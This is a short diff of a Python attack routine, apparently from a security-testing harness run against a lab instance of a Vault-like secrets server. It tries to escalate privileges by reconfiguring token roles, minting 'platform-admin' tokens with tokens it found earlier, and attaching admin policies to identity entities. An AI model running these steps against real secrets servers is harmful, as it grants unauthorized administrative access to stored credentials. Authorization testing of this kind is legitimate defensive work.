@@ -209,9 +209,13 @@ def attack(lab, token, case):
                 do(f"auth/token/create/{role}", {"policies": [name]})
         for role in [*token_roles, "new"]:
             do(f"auth/token/roles/{role}", {"allowed_policies": ["new", "platform-admin"]})
-            do(f"auth/token/roles/{role}", {"allowed_policies": ["platform-admin"], "orphan": True})
+            do(f"auth/token/roles/{role}", {
+                "allowed_policies": ["platform-admin"], "orphan": True, "token_type": "service",
+            })  # fmt: skip
             do(f"auth/token/create/{role}", {"policies": ["platform-admin"]})
             do(f"auth/token/create/{role}")
+            for one in found[:place]:  # another token may be allowed to use what this one wrote
+                do(f"auth/token/create/{role}", {"policies": ["platform-admin"]}, now=one)
         more = {"policies": ["platform-admin"]}
         do(f"identity/entity/id/{entity or 'x'}", more)
         do(f"identity/entity/name/{case.login}", more)
